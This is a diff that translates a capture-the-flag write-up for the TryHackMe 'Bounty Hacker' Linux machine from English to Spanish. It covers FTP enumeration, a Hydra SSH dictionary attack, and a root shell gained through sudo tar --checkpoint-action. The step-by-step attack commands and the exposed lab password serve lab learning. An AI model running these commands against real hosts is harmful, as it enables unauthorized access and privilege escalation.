@@ -1,38 +1,38 @@
 +++
 title = 'Bounty Hacker'
-description = 'Bounty Hacker is an easy Linux machine focused on FTP enumeration, credential discovery, and SSH password attacks.'
+description = 'Bounty Hacker es una máquina Linux de dificultad fácil centrada en la enumeración FTP, el descubrimiento de credenciales y los ataques de contraseñas mediante SSH.'
 date = '2026-12-20'
 difficulty = 'Easy' 
 draft = false
 featured = false
 icon = 'fa-solid fa-sack-dollar'
 +++
-# Objective
+# Objetivo
 
-The objective is to gain access to the machine using the information exposed through the FTP service and obtain root privileges by taking advantage of an insecure sudo configuration.
+El objetivo es acceder a la máquina utilizando la información expuesta a través del servicio FTP y obtener privilegios de root aprovechando una configuración insegura de sudo.
 
-## Skills
+## Habilidades
 
-- Port enumeration.
-- Anonymous FTP enumeration.
-- Credential discovery.
-- SSH brute force using Hydra.
-- Linux file system enumeration.
-- Privilege escalation through sudo.
+- Enumeración de puertos.
+- Enumeración de FTP anónimo.
+- Descubrimiento de credenciales.
+- Fuerza bruta por SSH utilizando Hydra.
+- Enumeración del sistema de archivos de Linux.
+- Escalada de privilegios mediante sudo.
 
 ---
 
-# 1. Reconnaissance
+# 1. Reconocimiento
 
-## Port scanning
+## Escaneo de puertos
 
-We perform an Nmap scan against the identified ports to obtain information about the available services and their versions.
+Realizamos un escaneo con Nmap de los puertos identificados para obtener información sobre los servicios disponibles y sus versiones.
 
 ```bash
 nmap -p 21,22,80 -sCV 10.128.155.168 -oN nmapscan
 ```
 
-The scan returns the following services:
+El escaneo devuelve los siguientes servicios:
 
 ```text
 PORT   STATE SERVICE VERSION
@@ -41,29 +41,29 @@ PORT   STATE SERVICE VERSION
 80/tcp open  http    Apache httpd 2.4.41 ((Ubuntu))
 ```
 
-## Open ports found
+## Puertos abiertos encontrados
 
-| Port | Service | Version |
+| Puerto | Servicio | Versión |
 | --- | --- | --- |
 | 21/TCP | FTP | vsftpd 3.0.5 |
 | 22/TCP | SSH | OpenSSH 8.2p1 |
 | 80/TCP | HTTP | Apache 2.4.41 |
 
-One of the most interesting results is obtained from the `ftp-anon` script:
+Uno de los resultados más interesantes se obtiene del script `ftp-anon`:
 
 ```text
 Anonymous FTP login allowed (FTP code 230)
 ```
 
-This indicates that the FTP server allows anonymous authentication. For this reason, we begin investigating this service.
+Esto indica que el servidor FTP permite la autenticación anónima. Por este motivo, comenzamos a investigar este servicio.
 
 ---
 
-# 2. FTP enumeration
+# 2. Enumeración FTP
 
-## Anonymous FTP access
+## Acceso FTP anónimo
 
-We connect to the FTP server using the `anonymous` username.
+Nos conectamos al servidor FTP utilizando el nombre de usuario `anonymous`.
 
 ```bash
 ftp 10.128.155.168
@@ -75,9 +75,9 @@ Name (10.128.155.168:root): anonymous
 230 Login successful.
 ```
 
-The server accepts the connection without requiring credentials associated with a specific user account.
+El servidor acepta la conexión sin requerir credenciales asociadas a una cuenta de usuario específica.
 
-We list the contents of the FTP directory.
+Listamos el contenido del directorio FTP.
 
 ```text
 ftp> dir
@@ -89,11 +89,11 @@ ftp> dir
 226 Directory send OK.
 ```
 
-Although the initial listing attempt returns an error, the client manages to retrieve the directory listing. We find two interesting files: `task.txt` and `locks.txt`.
+Aunque el primer intento de listar el directorio devuelve un error, el cliente consigue recuperar el listado. Encontramos dos archivos interesantes: `task.txt` y `locks.txt`.
 
-## Credential discovery
+## Descubrimiento de credenciales
 
-After retrieving the files, we inspect their contents locally, starting with `task.txt`.
+Tras recuperar los archivos, inspeccionamos su contenido de forma local, comenzando por `task.txt`.
 
 ```bash
 cat task.txt
@@ -106,9 +106,9 @@ cat task.txt
 -lin
 ```
 
-The task list is signed by `lin`, which gives us a potential username for the SSH service.
+La lista de tareas está firmada por `lin`, lo que nos proporciona un posible nombre de usuario para el servicio SSH.
 
-We then inspect `locks.txt`.
+A continuación, inspeccionamos `locks.txt`.
 
 ```bash
 cat locks.txt
@@ -120,36 +120,36 @@ ReDdr4g0nSynd!cat3
 [...]
 ```
 
-The file contains a list of possible passwords. Combined with the username obtained from `task.txt`, this provides the information needed to attempt authentication through SSH.
+El archivo contiene una lista de posibles contraseñas. Junto con el nombre de usuario obtenido de `task.txt`, disponemos de la información necesaria para intentar autenticarnos mediante SSH.
 
 ---
 
-# 3. Initial access
+# 3. Acceso inicial
 
-## SSH brute force
+## Fuerza bruta por SSH
 
-We use Hydra to perform a dictionary-based password attack against the SSH service within the TryHackMe lab. The username is `lin`, and `locks.txt` is used as the password list.
+Utilizamos Hydra para realizar un ataque de diccionario contra el servicio SSH dentro del laboratorio de TryHackMe. El nombre de usuario es `lin` y utilizamos `locks.txt` como lista de contraseñas.
 
 ```bash
 hydra -l lin -P locks.txt ssh://10.128.155.168
 ```
 
-The attack returns a valid password for the user.
+El ataque devuelve una contraseña válida para el usuario.
 
 ```text
 [22][ssh] host: 10.128.155.168   login: lin   password: RedDr4gonSynd1cat3
 1 of 1 target successfully completed, 1 valid password found
 ```
 
-Using the credentials obtained with Hydra, we can authenticate through SSH as `lin`.
+Utilizando las credenciales obtenidas con Hydra, podemos autenticarnos mediante SSH como `lin`.
 
 ```bash
 ssh lin@10.128.155.168
 ```
 
-## Obtaining the user flag
+## Obtención de la flag de usuario
 
-Once inside the machine, we find the `user.txt` file in the user's Desktop directory.
+Una vez dentro de la máquina, encontramos el archivo `user.txt` en el directorio Desktop del usuario.
 
 ```bash
 cd ~/Desktop
@@ -161,51 +161,51 @@ cat user.txt
 [REDACTED]
 ```
 
-This is how we obtain the first flag of the machine.
+De esta forma obtenemos la primera flag de la máquina.
 
 ---
 
-# 4. Privilege escalation
+# 4. Escalada de privilegios
 
-## Sudo permissions enumeration
+## Enumeración de permisos de sudo
 
-Once we have access to the system, we check which commands the current user is allowed to execute with elevated privileges.
+Una vez que tenemos acceso al sistema, comprobamos qué comandos puede ejecutar el usuario actual con privilegios elevados.
 
 ```bash
 sudo -l
 ```
 
-We obtain the following permission:
+Obtenemos el siguiente permiso:
 
 ```text
 User lin may run the following commands on ip-10-128-155-168:
     (root) /bin/tar
 ```
 
-This configuration allows `lin` to execute `tar` as root using sudo. Unlike a NOPASSWD rule, this permission requires authentication in the recorded session.
+Esta configuración permite a `lin` ejecutar `tar` como root mediante sudo. A diferencia de una regla NOPASSWD, este permiso requiere autenticación en la sesión registrada.
 
-Although `tar` is normally used to create and extract archives, it also supports executing external commands through its checkpoint functionality.
+Aunque `tar` se utiliza normalmente para crear y extraer archivos, también permite ejecutar comandos externos a través de su funcionalidad de puntos de control.
 
-## Exploiting tar
+## Explotación de tar
 
-We take advantage of this functionality to execute a shell with root privileges.
+Aprovechamos esta funcionalidad para ejecutar una shell con privilegios de root.
 
 ```bash
 sudo tar cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/sh
 ```
 
-The `--checkpoint` option establishes a checkpoint interval, while `--checkpoint-action` specifies the action to execute when a checkpoint is reached. Since `tar` is executed through sudo, the resulting shell runs with root privileges.
+La opción `--checkpoint` establece un intervalo de puntos de control, mientras que `--checkpoint-action` especifica la acción que se ejecutará al alcanzar un punto de control. Como `tar` se ejecuta mediante sudo, la shell resultante se ejecuta con privilegios de root.
 
-We verify our privileges using `whoami`.
+Verificamos nuestros privilegios utilizando `whoami`.
 
 ```text
 # whoami
 root
 ```
 
-## Obtaining the root flag
+## Obtención de la flag de root
 
-With root privileges, we can access the `/root` directory and read the final flag.
+Con privilegios de root, podemos acceder al directorio `/root` y leer la flag final.
 
 ```bash
 cd /root
@@ -217,19 +217,19 @@ cat root.txt
 [REDACTED]
 ```
 
-We obtain the final flag and complete the machine.
+Obtenemos la flag final y completamos la máquina.
 
 ---
 
-# 5. Conclusion
+# 5. Conclusión
 
-Bounty Hacker demonstrates how anonymous access to sensitive files, exposed credentials, and insecure sudo permissions can lead to the complete compromise of a Linux system.
+Bounty Hacker demuestra cómo el acceso anónimo a archivos sensibles, las credenciales expuestas y unos permisos de sudo inseguros pueden llevar al compromiso completo de un sistema Linux.
 
-Initial access is achieved by enumerating the FTP service and performing a dictionary attack against SSH. Root access is then obtained by exploiting the command execution functionality of `tar` through sudo.
+El acceso inicial se consigue enumerando el servicio FTP y realizando un ataque de diccionario contra SSH. Después, se consigue acceso como root aprovechando la funcionalidad de ejecución de comandos de `tar` mediante sudo.
 
-## Identified vulnerabilities
+## Vulnerabilidades identificadas
 
-- Anonymous FTP access to sensitive files.
-- Exposure of a username and potential passwords.
-- SSH authentication using a password contained in the exposed wordlist.
-- Insecure sudo permissions allowing command execution as root through `tar`.
+- Acceso FTP anónimo a archivos sensibles.
+- Exposición de un nombre de usuario y posibles contraseñas.
+- Autenticación SSH mediante una contraseña contenida en la lista de palabras expuesta.
+- Permisos de sudo inseguros que permiten la ejecución de comandos como root mediante `tar`.
